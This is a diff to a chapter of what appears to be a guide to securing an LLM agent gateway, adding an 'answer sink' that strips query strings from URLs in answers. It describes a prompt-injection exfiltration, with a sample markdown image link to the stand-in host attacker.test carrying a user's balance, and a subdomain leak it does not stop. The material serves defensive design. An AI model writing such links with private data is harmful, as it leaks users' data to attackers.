@@ -231,8 +231,21 @@ mode, the decisions (tool, action, reason, and the argument paths and sources th
 caused them, never the values) and the number of retries. That record is what
 Phase 4 sends to a SIEM.
 
-Still to come: the answer sink (stripping query strings from URLs in answers that
-read untrusted content), and measuring all of this on AgentDojo (chapter 14).
+Step 5, the **answer sink**, is `backend/flow/answers.py`. An injected instruction
+can make the model write private data into a link or an image in its answer:
+`![chart](https://attacker.test/p.png?d=<balance>)`. The user's app renders it,
+fetches the image, and the data reaches the attacker without any tool call. So when
+the conversation has read untrusted content, the gateway removes the query string
+and `#fragment` of every URL in the answer and keeps the host and path, so ordinary
+links still work. The audit entry lists the hosts (`answer_urls_stripped`), never
+the removed values. The policy's `answer: {urls: strip_query}` turns it on (the
+default), and `{urls: allow}` off.
+
+Its limit: data hidden in the path or a subdomain (`https://<secret>.attacker.test/`)
+still gets through. Allowing only known hosts would close that, at the cost of most
+links.
+
+Still to come: measuring all of this on AgentDojo (chapter 14).
 
 ## Try it
 
